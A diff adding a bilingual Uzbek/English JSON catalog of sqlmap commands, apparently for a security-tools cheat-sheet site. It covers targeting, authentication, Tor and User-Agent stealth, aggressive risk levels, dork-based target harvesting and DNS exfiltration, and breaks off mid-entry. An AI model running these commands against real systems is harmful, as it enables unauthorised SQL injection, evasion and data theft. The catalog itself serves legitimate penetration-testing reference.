@@ -1,0 +1,2774 @@
+{
+  "$schema": "../../schema/tool.v1.json",
+  "schema_version": 1,
+  "tool": {
+    "slug": "sqlmap",
+    "name": "sqlmap",
+    "section": "web",
+    "description": {
+      "uz": "SQL in'ektsiya zaifliklarini avtomatik aniqlash va ekspluatatsiya qilish uchun vosita.",
+      "en": "Automatic SQL injection detection and exploitation tool."
+    },
+    "homepage": "https://sqlmap.org",
+    "repo": "https://github.com/sqlmapproject/sqlmap",
+    "icon": {
+      "type": "letter",
+      "value": "S"
+    },
+    "os": [
+      "linux",
+      "macos",
+      "windows"
+    ],
+    "install": [
+      {
+        "method": "apt",
+        "command": "sudo apt install -y sqlmap"
+      },
+      {
+        "method": "brew",
+        "command": "brew install sqlmap"
+      },
+      {
+        "method": "pip",
+        "command": "pip install sqlmap"
+      }
+    ],
+    "tags": [
+      "real"
+    ]
+  },
+  "categories": [
+    {
+      "slug": "target-input",
+      "order": 10,
+      "name": {
+        "uz": "Nishonni kiritish",
+        "en": "Target input"
+      }
+    },
+    {
+      "slug": "request-auth",
+      "order": 20,
+      "name": {
+        "uz": "So'rov va autentifikatsiya",
+        "en": "Request and authentication"
+      }
+    },
+    {
+      "slug": "detection-technique",
+      "order": 30,
+      "name": {
+        "uz": "Aniqlash va texnikalar",
+        "en": "Detection and techniques"
+      }
+    },
+    {
+      "slug": "enumeration",
+      "order": 40,
+      "name": {
+        "uz": "Sanab chiqish",
+        "en": "Enumeration"
+      }
+    },
+    {
+      "slug": "exploitation",
+      "order": 50,
+      "name": {
+        "uz": "Ekspluatatsiya",
+        "en": "Exploitation"
+      }
+    },
+    {
+      "slug": "evasion-performance",
+      "order": 60,
+      "name": {
+        "uz": "Aylanib o'tish va unumdorlik",
+        "en": "Evasion and performance"
+      }
+    },
+    {
+      "slug": "automation-misc",
+      "order": 70,
+      "name": {
+        "uz": "Avtomatlashtirish va boshqalar",
+        "en": "Automation and misc"
+      }
+    }
+  ],
+  "commands": [
+    {
+      "id": "01M8V4XGX542B2RYAGX3FXFXVM",
+      "category": "target-input",
+      "title": {
+        "uz": "URL manzilni nishon qilish",
+        "en": "Target a URL"
+      },
+      "command": "sqlmap -u \"{{URL}}\"",
+      "explanation": {
+        "uz": {
+          "summary": "GET parametrli URL manzilni SQL in'ektsiyaga tekshirishning eng boshlang'ich usuli.",
+          "flags": [
+            {
+              "flag": "-u, --url",
+              "desc": "Nishon URL manzili."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Scans a GET-parameterized URL for SQL injection; the most basic sqlmap invocation.",
+          "flags": [
+            {
+              "flag": "-u, --url",
+              "desc": "Target URL."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XGXQZPZ8QTX4DKYKE8PF",
+      "category": "target-input",
+      "title": {
+        "uz": "POST ma'lumotini tekshirish",
+        "en": "Test POST data"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --data=\"id=1\"",
+      "explanation": {
+        "uz": {
+          "summary": "POST so'rov tanasidagi parametrlarni ham in'ektsiyaga tekshiradi.",
+          "flags": [
+            {
+              "flag": "--data",
+              "desc": "POST orqali yuboriladigan ma'lumot qatori."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Also tests parameters sent in the POST body for injection.",
+          "flags": [
+            {
+              "flag": "--data",
+              "desc": "Data string sent via POST."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XGY93TRT67X2C74GRKQ8",
+      "category": "target-input",
+      "title": {
+        "uz": "Burp/WebScarab log faylidan nishonlarni olish",
+        "en": "Parse targets from a proxy log"
+      },
+      "command": "sqlmap -l {{FILE}}",
+      "explanation": {
+        "uz": {
+          "summary": "Burp yoki WebScarab proksi logidagi barcha so'rovlarni nishon sifatida ishlatadi.",
+          "flags": [
+            {
+              "flag": "-l",
+              "desc": "Proksi log faylining yo'li."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Uses every request captured in a Burp or WebScarab proxy log file as targets.",
+          "flags": [
+            {
+              "flag": "-l",
+              "desc": "Path to the proxy log file."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XGYYYFE4DS95G3JER5JE",
+      "category": "target-input",
+      "title": {
+        "uz": "Bir nechta nishonni fayldan skanerlash",
+        "en": "Scan multiple targets from a file"
+      },
+      "command": "sqlmap -m {{FILE}}",
+      "explanation": {
+        "uz": {
+          "summary": "Har bir qatorida bitta URL bo'lgan faylni o'qib, barchasini ketma-ket tekshiradi.",
+          "flags": [
+            {
+              "flag": "-m",
+              "desc": "URL manzillar ro'yxati saqlangan fayl."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Reads a file with one URL per line and tests each target in sequence.",
+          "flags": [
+            {
+              "flag": "-m",
+              "desc": "File holding the list of target URLs."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "real",
+        "noisy"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XGZVT0X90NH65R27D4TB",
+      "category": "target-input",
+      "title": {
+        "uz": "Saqlangan HTTP so'rovni fayldan yuklash",
+        "en": "Load a raw HTTP request from a file"
+      },
+      "command": "sqlmap -r {{FILE}}",
+      "explanation": {
+        "uz": {
+          "summary": "Burp'dan saqlangan xom HTTP so'rovni to'g'ridan-to'g'ri o'qib, barcha header va parametrlarni saqlab qoladi.",
+          "flags": [
+            {
+              "flag": "-r",
+              "desc": "Xom HTTP so'rovi yozilgan fayl."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Loads a raw HTTP request (e.g. saved from Burp) and preserves all its headers and parameters.",
+          "flags": [
+            {
+              "flag": "-r",
+              "desc": "File containing the raw HTTP request."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH0GX3ADZHGXS3BAE0BT",
+      "category": "target-input",
+      "title": {
+        "uz": "Qidiruv tizimi dorki orqali nishonlarni topish",
+        "en": "Find targets via a search engine dork"
+      },
+      "command": "sqlmap -g \"inurl:php?id=\"",
+      "explanation": {
+        "uz": {
+          "summary": "Google dork natijalarini avtomatik ravishda nishon URL manzillari sifatida yig'ib, har birini tekshiradi.",
+          "flags": [
+            {
+              "flag": "-g, --dork",
+              "desc": "Qidiruv so'rovi (dork)."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Automatically collects search-engine dork results as target URLs and tests each one.",
+          "flags": [
+            {
+              "flag": "-g, --dork",
+              "desc": "The search-engine dork query."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "noisy"
+      ],
+      "risk": "noisy",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH15PQQ1YH4N5VJ2QHBD",
+      "category": "target-input",
+      "title": {
+        "uz": "Konfiguratsiya faylidan parametrlarni yuklash",
+        "en": "Load options from an INI config file"
+      },
+      "command": "sqlmap -c {{FILE}}",
+      "explanation": {
+        "uz": {
+          "summary": "Oldindan saqlangan sozlamalar faylidan barcha opsiyalarni o'qib ishga tushiradi, bir xil sozlamalarni qayta ishlatish uchun qulay.",
+          "flags": [
+            {
+              "flag": "-c",
+              "desc": "INI formatdagi konfiguratsiya fayli."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Loads all options from a previously saved INI config file, useful for repeating the same setup.",
+          "flags": [
+            {
+              "flag": "-c",
+              "desc": "Configuration file in INI format."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH1RX8NXS7TXKG87Q46T",
+      "category": "request-auth",
+      "title": {
+        "uz": "Cookie header orqali test qilish",
+        "en": "Send a session cookie"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --cookie=\"PHPSESSID=<TOKEN>\"",
+      "explanation": {
+        "uz": {
+          "summary": "Avtorizatsiya talab qiladigan sahifalarni tekshirish uchun Cookie headerini qo'shadi.",
+          "flags": [
+            {
+              "flag": "--cookie",
+              "desc": "Yuboriladigan Cookie header qiymati."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Adds a Cookie header so pages behind a login/session can be tested.",
+          "flags": [
+            {
+              "flag": "--cookie",
+              "desc": "The Cookie header value to send."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH2BJFZSYB00CB841VYC",
+      "category": "request-auth",
+      "title": {
+        "uz": "Qo'shimcha header qo'shish",
+        "en": "Add a custom header"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -H \"X-Forwarded-For: 10.0.0.1\"",
+      "explanation": {
+        "uz": {
+          "summary": "Har qanday maxsus HTTP headerini so'rovga qo'shib yuboradi, masalan X-Forwarded-For orqali IP spoofing testlari uchun.",
+          "flags": [
+            {
+              "flag": "-H, --header",
+              "desc": "Qo'shiladigan header: nom va qiymat."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Injects an arbitrary custom HTTP header into the request, e.g. for X-Forwarded-For based IP spoofing tests.",
+          "flags": [
+            {
+              "flag": "-H, --header",
+              "desc": "Custom header name and value to add."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH2ZTD50S3ZEYQFEW8ZJ",
+      "category": "request-auth",
+      "title": {
+        "uz": "User-Agent qiymatini o'zgartirish",
+        "en": "Set a custom User-Agent"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -A \"Mozilla/5.0\"",
+      "explanation": {
+        "uz": {
+          "summary": "WAF yoki loglarda ko'zga tashlanmaslik uchun User-Agent qiymatini qo'lda belgilaydi.",
+          "flags": [
+            {
+              "flag": "-A, --user-agent",
+              "desc": "Yuboriladigan User-Agent qiymati."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Sets a custom User-Agent value, useful to avoid standing out in logs or against simple WAF rules.",
+          "flags": [
+            {
+              "flag": "-A, --user-agent",
+              "desc": "The User-Agent string to send."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH3Q58973JE66WV2X0CP",
+      "category": "request-auth",
+      "title": {
+        "uz": "Tasodifiy User-Agent tanlash",
+        "en": "Use a random User-Agent"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --random-agent",
+      "explanation": {
+        "uz": {
+          "summary": "Har bir ishga tushirishda ro'yxatdan tasodifiy haqiqiy brauzer User-Agentini tanlaydi.",
+          "flags": [
+            {
+              "flag": "--random-agent",
+              "desc": "Ro'yxatdagi haqiqiy User-Agentlardan birini tasodifiy tanlaydi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Picks a random real-browser User-Agent from a built-in list for each run.",
+          "flags": [
+            {
+              "flag": "--random-agent",
+              "desc": "Randomly selects one of the built-in real User-Agent strings."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "stealth"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH4KKKZ3W5S2P49DEWAV",
+      "category": "request-auth",
+      "title": {
+        "uz": "HTTP metodini o'zgartirish",
+        "en": "Force a specific HTTP method"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -X PUT",
+      "explanation": {
+        "uz": {
+          "summary": "API endpointlarini PUT, DELETE kabi metodlar orqali tekshirish kerak bo'lganda ishlatiladi.",
+          "flags": [
+            {
+              "flag": "-X, --method",
+              "desc": "Majburlanadigan HTTP metodi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Forces a given HTTP method (PUT, DELETE, etc.), useful for testing API endpoints that expect it.",
+          "flags": [
+            {
+              "flag": "-X, --method",
+              "desc": "The HTTP method to force."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH58DJ5YCGWF5H170WV9",
+      "category": "request-auth",
+      "title": {
+        "uz": "HTTP autentifikatsiya ma'lumotlarini berish",
+        "en": "Provide HTTP authentication credentials"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --auth-type=Basic --auth-cred=\"{{USER}}:password\"",
+      "explanation": {
+        "uz": {
+          "summary": "Basic, Digest yoki Bearer kabi HTTP autentifikatsiyasi bilan himoyalangan sahifalarni tekshirish uchun login ma'lumotlarini beradi.",
+          "flags": [
+            {
+              "flag": "--auth-type",
+              "desc": "Autentifikatsiya turi (Basic, Digest, Bearer, ...)."
+            },
+            {
+              "flag": "--auth-cred",
+              "desc": "login:parol shaklidagi ma'lumotlar."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Supplies login credentials for pages protected by HTTP Basic, Digest or Bearer authentication.",
+          "flags": [
+            {
+              "flag": "--auth-type",
+              "desc": "Authentication type (Basic, Digest, Bearer, ...)."
+            },
+            {
+              "flag": "--auth-cred",
+              "desc": "Credentials in name:password form."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH5XNCSWNHEQZ19ENEDQ",
+      "category": "request-auth",
+      "title": {
+        "uz": "Proksi orqali ulanish",
+        "en": "Route traffic through a proxy"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --proxy=\"http://127.0.0.1:8080\"",
+      "explanation": {
+        "uz": {
+          "summary": "Barcha so'rovlarni Burp yoki boshqa proksi orqali yo'naltirib, trafikni kuzatish imkonini beradi.",
+          "flags": [
+            {
+              "flag": "--proxy",
+              "desc": "HTTP/HTTPS proksi manzili."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Routes all requests through Burp or another intercepting proxy so traffic can be observed.",
+          "flags": [
+            {
+              "flag": "--proxy",
+              "desc": "HTTP/HTTPS proxy address."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH6G307KK92ZBT60YSFY",
+      "category": "request-auth",
+      "title": {
+        "uz": "Tor tarmog'i orqali anonim test qilish",
+        "en": "Test anonymously via Tor"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --tor --check-tor",
+      "explanation": {
+        "uz": {
+          "summary": "So'rovlarni Tor orqali yuboradi va Tor to'g'ri ishlatilayotganini tasdiqlaydi.",
+          "flags": [
+            {
+              "flag": "--tor",
+              "desc": "So'rovlarni Tor anonimlik tarmog'i orqali yuboradi."
+            },
+            {
+              "flag": "--check-tor",
+              "desc": "Tor to'g'ri ishlatilayotganini tekshiradi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Routes requests through Tor and verifies that Tor is actually being used.",
+          "flags": [
+            {
+              "flag": "--tor",
+              "desc": "Routes requests through the Tor anonymity network."
+            },
+            {
+              "flag": "--check-tor",
+              "desc": "Verifies that Tor is being used correctly."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real",
+        "stealth"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH76K13Y79QK4V1NEH34",
+      "category": "request-auth",
+      "title": {
+        "uz": "SSL/HTTPS ishlatishni majburlash",
+        "en": "Force SSL/HTTPS"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --force-ssl",
+      "explanation": {
+        "uz": {
+          "summary": "Server HTTP va HTTPS'ni bir xil portda qabul qilganda HTTPS orqali ulanishni majburlaydi.",
+          "flags": [
+            {
+              "flag": "--force-ssl",
+              "desc": "Ulanishni majburiy SSL/HTTPS orqali o'rnatadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Forces an HTTPS connection when a server accepts both HTTP and HTTPS on the same port.",
+          "flags": [
+            {
+              "flag": "--force-ssl",
+              "desc": "Forces the connection to use SSL/HTTPS."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH7V0BXA5N0BCEFKY22C",
+      "category": "request-auth",
+      "title": {
+        "uz": "Oldindan tayinlangan javoblarni o'rnatish",
+        "en": "Pre-set interactive answers"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --answers=\"quit=N,follow=N\"",
+      "explanation": {
+        "uz": {
+          "summary": "sqlmap o'rtada savol berganda avtomatik javob berish uchun oldindan belgilangan javoblarni o'rnatadi.",
+          "flags": [
+            {
+              "flag": "--answers",
+              "desc": "savol=javob juftliklari, vergul bilan ajratilgan."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Pre-defines answers to interactive prompts sqlmap would otherwise ask during the run.",
+          "flags": [
+            {
+              "flag": "--answers",
+              "desc": "Comma-separated question=answer pairs."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH8CMBTCEDPZ3CPPJTMJ",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Faqat bitta parametrni tekshirish",
+        "en": "Test only one parameter"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -p id",
+      "explanation": {
+        "uz": {
+          "summary": "Barcha parametrlar o'rniga faqat ko'rsatilgan parametrni tekshirib, skanerlashni tezlashtiradi.",
+          "flags": [
+            {
+              "flag": "-p",
+              "desc": "Tekshiriladigan parametr nomi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Limits testing to the specified parameter only, speeding up the scan.",
+          "flags": [
+            {
+              "flag": "-p",
+              "desc": "Name of the parameter to test."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH8WHMXHQR2N90YRMF2D",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Parametrlarni testdan chiqarib tashlash",
+        "en": "Skip specific parameters"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --skip=id",
+      "explanation": {
+        "uz": {
+          "summary": "Ko'rsatilgan parametrni (masalan, CSRF tokenini) testdan chetlab o'tadi.",
+          "flags": [
+            {
+              "flag": "--skip",
+              "desc": "Testdan chiqariladigan parametr nomi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Excludes a given parameter (e.g. a CSRF token) from testing.",
+          "flags": [
+            {
+              "flag": "--skip",
+              "desc": "Name of the parameter to skip."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XH9N8S9FJ3A6TYFBJ2RX",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Test chuqurligini oshirish",
+        "en": "Increase the test level"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --level=5",
+      "explanation": {
+        "uz": {
+          "summary": "Chuqurroq testlar (headerlar, cookielarni ham tekshirish) uchun darajani 1-5 oralig'ida oshiradi.",
+          "flags": [
+            {
+              "flag": "--level",
+              "desc": "Testlar chuqurligi, 1-5 (standart 1)."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Raises the test depth (1-5), also probing headers and cookies for injection.",
+          "flags": [
+            {
+              "flag": "--level",
+              "desc": "Depth of tests to perform, 1-5 (default 1)."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHAA5M4F420256TDWXGW",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Test xavf darajasini oshirish",
+        "en": "Increase the test risk"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --risk=3",
+      "explanation": {
+        "uz": {
+          "summary": "Ma'lumotlar bazasiga zarar yetkazishi mumkin bo'lgan agressiv testlarni ham yoqadi; ehtiyotkorlik bilan ishlating.",
+          "flags": [
+            {
+              "flag": "--risk",
+              "desc": "Testlar xavf darajasi, 1-3 (standart 1)."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Enables more aggressive tests that can potentially affect the database; use with caution.",
+          "flags": [
+            {
+              "flag": "--risk",
+              "desc": "Risk of tests to perform, 1-3 (default 1)."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHAZJCHJ7DJB45DDN4RR",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Aniq in'ektsiya texnikalarini tanlash",
+        "en": "Select specific injection techniques"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --technique=BEU",
+      "explanation": {
+        "uz": {
+          "summary": "Faqat ko'rsatilgan SQLi texnikalari (Boolean, Error-based, UNION) bilan tekshiradi, boshqalarini o'chiradi.",
+          "flags": [
+            {
+              "flag": "--technique",
+              "desc": "Ishlatiladigan texnikalar harflari (B,E,U,S,T,Q)."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Restricts testing to the given SQLi techniques (Boolean, Error-based, UNION), skipping the rest.",
+          "flags": [
+            {
+              "flag": "--technique",
+              "desc": "Letters of the techniques to use (B,E,U,S,T,Q)."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHBNST710KX29KX3MXK2",
+      "category": "detection-technique",
+      "title": {
+        "uz": "DBMS turini majburlash",
+        "en": "Force the back-end DBMS"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --dbms=MySQL",
+      "explanation": {
+        "uz": {
+          "summary": "Backend DBMS allaqachon ma'lum bo'lsa, uni qo'lda ko'rsatib aniqlash bosqichini tezlashtiradi.",
+          "flags": [
+            {
+              "flag": "--dbms",
+              "desc": "Majburlanadigan DBMS nomi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Specifies the back-end DBMS when already known, skipping the fingerprinting step.",
+          "flags": [
+            {
+              "flag": "--dbms",
+              "desc": "Name of the DBMS to force."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHCDX3YFMSVDDSG5NAM8",
+      "category": "detection-technique",
+      "title": {
+        "uz": "To'g'ri javobni aniqlovchi matn",
+        "en": "Match a string for the true response"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --string=\"Welcome\"",
+      "explanation": {
+        "uz": {
+          "summary": "Boolean-based in'ektsiyani aniq topish uchun so'rov rost bo'lganda sahifada chiqadigan matnni ko'rsatadi.",
+          "flags": [
+            {
+              "flag": "--string",
+              "desc": "Rost javobda topiladigan matn."
+            }
+          ]
+        },
+        "en": {
+          "summary": "For boolean-based injection, specifies a string that appears when the query evaluates to true.",
+          "flags": [
+            {
+              "flag": "--string",
+              "desc": "String to match when the query is true."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHD0PDJB5HKD3X8GPS0S",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Noto'g'ri javobni aniqlovchi matn",
+        "en": "Match a string for the false response"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --not-string=\"error\"",
+      "explanation": {
+        "uz": {
+          "summary": "So'rov yolg'on bo'lganda sahifada paydo bo'ladigan matnni ko'rsatib, aniqlikni oshiradi.",
+          "flags": [
+            {
+              "flag": "--not-string",
+              "desc": "Yolg'on javobda topiladigan matn."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Specifies a string that appears when the query is false, improving detection accuracy.",
+          "flags": [
+            {
+              "flag": "--not-string",
+              "desc": "String to match when the query is false."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHDH13KP69A3F6EHBHAT",
+      "category": "detection-technique",
+      "title": {
+        "uz": "HTTP kodi bo'yicha true/false aniqlash",
+        "en": "Match an HTTP code for true/false"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --code=200",
+      "explanation": {
+        "uz": {
+          "summary": "Sahifa matni o'zgarmaganda ham, javob kodidagi farq orqali in'ektsiyani aniqlaydi.",
+          "flags": [
+            {
+              "flag": "--code",
+              "desc": "Rost javobda qaytadigan HTTP kodi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Detects injection from a difference in the HTTP response code even when page content looks the same.",
+          "flags": [
+            {
+              "flag": "--code",
+              "desc": "HTTP code expected for a true response."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHE2Z1V0GA6WTA31X49T",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Kengaytirilgan DBMS versiyasini aniqlash",
+        "en": "Perform extensive DBMS fingerprinting"
+      },
+      "command": "sqlmap -u \"{{URL}}\" -f",
+      "explanation": {
+        "uz": {
+          "summary": "DBMS nomi va versiyasini, shu jumladan patch darajasigacha, chuqur tekshiradi.",
+          "flags": [
+            {
+              "flag": "-f, --fingerprint",
+              "desc": "Kengaytirilgan DBMS fingerprint rejimini yoqadi."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Performs a deep fingerprint of the DBMS name and version, down to the patch level.",
+          "flags": [
+            {
+              "flag": "-f, --fingerprint",
+              "desc": "Enables extensive DBMS fingerprinting."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHEK18ZYR9V8JXP03MPY",
+      "category": "detection-technique",
+      "title": {
+        "uz": "UNION ustunlar sonini tekshirish",
+        "en": "Probe the UNION column count"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --union-cols=1-10",
+      "explanation": {
+        "uz": {
+          "summary": "UNION-based in'ektsiya uchun to'g'ri ustun sonini topish oralig'ini qo'lda belgilaydi.",
+          "flags": [
+            {
+              "flag": "--union-cols",
+              "desc": "Sinaladigan ustunlar soni oralig'i."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Manually sets the range to brute-force for the correct column count in UNION-based injection.",
+          "flags": [
+            {
+              "flag": "--union-cols",
+              "desc": "Range of column counts to try."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHF4ZEVFDRHVK2MSAR0Q",
+      "category": "detection-technique",
+      "title": {
+        "uz": "Time-based kechikish vaqtini sozlash",
+        "en": "Tune the time-based delay"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --time-sec=10",
+      "explanation": {
+        "uz": {
+          "summary": "Sekin tarmoqlarda noto'g'ri musbat natijalarni kamaytirish uchun DBMS javobidagi kechikishni oshiradi.",
+          "flags": [
+            {
+              "flag": "--time-sec",
+              "desc": "Kechikish soniyalarda (standart 5)."
+            }
+          ]
+        },
+        "en": {
+          "summary": "Increases the DBMS response delay to reduce false positives on slow networks.",
+          "flags": [
+            {
+              "flag": "--time-sec",
+              "desc": "Delay in seconds (default 5)."
+            }
+          ]
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "real"
+      ],
+      "risk": "attack",
+      "created": "2026-12-02",
+      "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8V4XHFN4NG7764YZ0948W29",
+      "category": "detection-technique",
+      "title": {
+        "uz": "DNS orqali ma'lumot chiqarib olish",
+        "en": "Exfiltrate data via DNS"
+      },
+      "command": "sqlmap -u \"{{URL}}\" --dns-domain={{DOMAIN}}",
+      "explanation": {
+        "uz": {
